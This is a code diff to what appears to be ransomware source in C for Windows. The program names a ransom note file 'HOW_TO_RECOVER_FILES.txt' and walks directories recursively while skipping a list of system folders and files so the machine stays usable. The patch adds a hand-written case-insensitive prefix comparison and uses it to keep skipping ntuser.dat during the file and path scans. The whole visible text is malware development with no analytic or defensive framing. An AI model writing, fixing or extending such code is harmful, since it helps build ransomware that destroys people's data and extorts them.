@@ -28,6 +28,16 @@
 #pragma comment(linker, "/MERGE:.rdata=.text")
 
 #define NOTE_FILE_NAME L"HOW_TO_RECOVER_FILES.txt"
+static BOOL _prefix_ci(LPCWSTR a, LPCWSTR b, int n) {
+    for (int i = 0; i < n; i++) {
+        WCHAR x = a[i], y = b[i];
+        if (x >= L'A' && x <= L'Z') x += 32;
+        if (y >= L'A' && y <= L'Z') y += 32;
+        if (x != y) return FALSE;
+        if (!x) return TRUE;
+    }
+    return TRUE;
+}
 
 static const WCHAR* black[] = {
     0, L"AppData", L"Boot", L"Windows", L"Windows.old", L"System Volume Information", L"$WinREAgent", L"Recovery", L"PerfLogs", L"Config.Msi", L"MSOCache", L"OneDriveTemp", L"pagefile.sys", L"hiberfil.sys", L"swapfile.sys", L"DumpStack.log.tmp",
@@ -361,7 +371,7 @@ void find_files_recursive(LPCWSTR dirPath)
         {
             do
             {
-                if (!lstrncmpiW(fd.cFileName, L"ntuser.dat", 10)) goto skip;
+                if (_prefix_ci(fd.cFileName, L"ntuser.dat", 10)) goto skip;
                 for (DWORD i = 0; i < _countof(black); ++i) {
                     if (black[i] && !lstrcmpiW(fd.cFileName, black[i])) {
                         goto skip;
@@ -448,7 +458,7 @@ void find_paths_recursive(LPWSTR dirPath)
             {
                 if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)
                 {
-                    if (!lstrncmpiW(fd.cFileName, L"ntuser.dat", 10)) goto skip;
+                    if (_prefix_ci(fd.cFileName, L"ntuser.dat", 10)) goto skip;
                 for (DWORD i = 0; i < _countof(black); ++i) {
                         if (black[i] && !lstrcmpiW(fd.cFileName, black[i])) {
                             goto skip;
